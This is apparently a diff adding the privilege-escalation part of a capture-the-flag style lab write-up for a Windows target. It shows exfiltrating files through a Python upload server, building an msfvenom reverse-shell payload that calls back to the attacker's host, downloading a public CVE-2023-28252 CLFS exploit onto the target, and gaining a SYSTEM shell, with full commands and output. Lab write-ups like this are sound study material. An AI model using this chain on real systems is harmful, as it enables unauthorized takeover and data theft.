@@ -128,4 +128,187 @@ type \users\sam.emerson\desktop\user.txt
 PS C:\Windows\system32> 
 ````
 
+From here on out is smooth sailing. While ennumerating the target machine as Sam, we find something very insteresting inside sam's documents:
+````
+PS C:\users\sam.emerson\documents> gci -Force
+gci -Force
 
+
+    Directory: C:\users\sam.emerson\documents
+
+
+Mode                 LastWriteTime         Length Name                                                                 
+----                 -------------         ------ ----                                                                 
+d--hsl         9/18/2023   1:11 PM                My Music                                                             
+d--hsl         9/18/2023   1:11 PM                My Pictures                                                          
+d--hsl         9/18/2023   1:11 PM                My Videos                                                            
+-a----         9/21/2023   9:18 AM          14158 CVE-2023-28252_Summary.pdf                                           
+-a-hs-         9/18/2023   1:12 PM            402 desktop.ini                                                          
+-a----         9/26/2023   1:06 PM           1113 watchdog.ps1                                                         
+````
+
+This CVE code refers to this here: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2023-28252 a privilege escalation vulnanerability that has long since beem patched. Let's see what this .pdf says. First create a python file named "upload_server.py" with the following contents:
+````
+from http.server import HTTPServer, BaseHTTPRequestHandler
+from pathlib import Path
+
+class UploadHandler(BaseHTTPRequestHandler):
+    def do_POST(self):
+        length = int(self.headers['Content-Length'])
+        filename = Path(self.path).name
+
+        data = self.rfile.read(length)
+        Path(filename).write_bytes(data)
+
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"Upload successful")
+
+        print(f"Received: {filename} ({length} bytes)")
+
+HTTPServer(("0.0.0.0", 8000), UploadHandler).serve_forever()
+````
+This is a simple python server tha'll allow us to receive something from the target. Send a POST request with the .pdf file:
+````
+Invoke-WebRequest -Uri http://<your-ip>:8000/CVE-2023-28252_Summary.pdf -Method POST -InFile C:\Users\sam.emerson\documents\CVE-2023-28252_Summary.pdf
+````
+See that we got the file:
+````
+└─$ python upload_server.py                      
+10.129.229.128 - - [03/Dec/2026 09:27:16] "POST /CVE-2023-28252_Summary.pdf HTTP/1.1" 200 -
+Received: CVE-2023-28252_Summary.pdf (14158 bytes)
+10.129.229.128 - - [03/Dec/2026 09:27:49] "POST /watchdog.ps1 HTTP/1.1" 200 -
+Received: watchdog.ps1 (1113 bytes)
+````
+
+Inside it is a brief summary of the CVE that connects it to a hansomware group that was very active at the time:
+
+<img width="1572" height="716" alt="image" src="https://github.com/user-attachments/assets/83df5e54-c60d-4640-90b1-fa72b73256c6" />
+
+"Immediate Patching: We strongly recommend applying the security patch released by Microsoft for CVE-2023-28252 as soon as possible to mitigate the risk associated with this vulnerability. Failing to do so could leave our servers exposed to potential exploitation."
+
+Ok, they must surely have patched this. Right? To check type systeminfo at the sam.emerson shell:
+````
+Hotfix(s):                 N/A
+
+````
+Oh no... Oh well, that means that it's a clear path from here on. I googled CVE-2023-28252 PoC and found this https://github.com/bkstephen/Compiled-PoC-Binary-For-CVE-2023-28252.
+Clone that to your machine and navigate to where the binary is:
+````
+cd Compiled-PoC-Binary-For-CVE-2023-28252/x64/Release
+````
+Now we'll create a reverse shell with meterpreter:
+````
+msfvenom -a x86 -p windows/shell_reverse_tcp LHOST=<your-ip> LPORT=9001 -f exe -o payload.exe
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+No encoder specified, outputting raw payload
+Payload size: 324 bytes
+Final size of exe file: 7168 bytes
+Saved as: payload.exe
+````
+
+Now, we start a python serer to uplaod the PoC and the payload to the target:
+````
+python -m http-server
+````
+From sam's shell send the get requests with curl.exe:
+````
+curl.exe -o clfs_eop.exe http://<your-ip>:8000/clfs_eop.exe
+````
+And also for the payload:
+````
+curl.exe -o payload.exe http://<your-ip>:8000/payload.exe
+````
+As you can see it succeeded:
+````
+PS C:\users\sam.emerson\documents> dir
+dir
+
+
+    Directory: C:\users\sam.emerson\documents
+
+
+Mode                 LastWriteTime         Length Name                                                                 
+----                 -------------         ------ ----                                                                 
+-a----         12/3/2026   5:21 AM         351232 clfd_eop.exe                                                         
+-a----         9/21/2023   9:18 AM          14158 CVE-2023-28252_Summary.pdf                                           
+-a----         12/3/2026   5:32 AM           7168 payload.exe                                                          
+-a----         9/26/2023   1:06 PM           1113 watchdog.ps1   
+````
+Start a listener at the port you chose:
+````
+nc -lnvp 9001
+````
+
+Now just exec the PoC passing the payload to it:
+````
+PS C:\users\sam.emerson\documents> .\clfd_eop.exe payload.exe
+.\clfd_eop.exe payload.exe
+[+] Incorrect number of arguments ... using default value 1208 and flag 1 for w11 and w10
+
+
+ARGUMENTS
+[+] TOKEN OFFSET 4b8
+[+] FLAG 1
+
+
+VIRTUAL ADDRESSES AND OFFSETS
+[+] NtFsControlFile Address --> 00007FFD3C944240
+[+] pool NpAt VirtualAddress -->FFFFC90CB83FF000
+[+] MY EPROCESSS FFFFA68114C300C0
+[+] SYSTEM EPROCESSS FFFFA6810F4EF040
+[+] _ETHREAD ADDRESS FFFFA68112E41080
+[+] PREVIOUS MODE ADDRESS FFFFA68112E412B2
+[+] Offset ClfsEarlierLsn --------------------------> 0000000000013220
+[+] Offset ClfsMgmtDeregisterManagedClient --------------------------> 000000000002BFB0
+[+] Kernel ClfsEarlierLsn --------------------------> FFFFF80758613220
+[+] Kernel ClfsMgmtDeregisterManagedClient --------------------------> FFFFF8075862BFB0
+[+] Offset RtlClearBit --------------------------> 0000000000343010
+[+] Offset PoFxProcessorNotification --------------------------> 00000000003DBD00
+[+] Offset SeSetAccessStateGenericMapping --------------------------> 00000000009C87B0
+[+] Kernel RtlClearBit --------------------------> FFFFF80754F43010
+[+] Kernel SeSetAccessStateGenericMapping --------------------------> FFFFF807555C87B0
+
+[+] Kernel PoFxProcessorNotification --------------------------> FFFFF80754FDBD00
+
+
+PATHS
+[+] Folder Public Path = C:\Users\Public
+[+] Base log file name path= LOG:C:\Users\Public\96
+[+] Base file path = C:\Users\Public\96.blf
+[+] Container file name path = C:\Users\Public\.p_96
+Last kernel CLFS address = FFFFC90CB1EB7000
+numero de tags CLFS founded 9
+
+Last kernel CLFS address = FFFFC90CBB4EE000
+numero de tags CLFS founded 1
+
+[+] Log file handle: 0000000000000104
+[+] Pool CLFS kernel address: FFFFC90CBB4EE000
+
+number of pipes created =5000
+
+number of pipes created =4000
+TRIGGER START
+System_token_value: 4141414141414141
+TRYING AGAIN
+TRIGGER START
+System_token_value: FFFFC90CB18654FE
+SYSTEM TOKEN CAPTURED
+Closing Handle
+ACTUAL USER=SYSTEM
+````
+
+And get shell as system:
+
+````
+└─$ nc -lvnp 9001                             
+listening on [any] 9001 ...
+connect to [10.10.17.219] from (UNKNOWN) [10.129.229.128] 63388
+Microsoft Windows [Version 10.0.22000.1761]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\users\sam.emerson\documents>whoami
+whoami
+nt authority\system
+````
